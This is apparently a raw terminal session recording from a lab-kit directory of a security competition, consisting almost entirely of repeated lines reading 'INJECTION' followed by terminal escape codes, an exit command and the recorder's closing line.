+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+
+
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit
+[?2004l]133;C\]666;vte.shell.preexec!\exit
+
+Script done on 2026-12-07 14:05:15-03:00 [COMMAND_EXIT_CODE="0"]
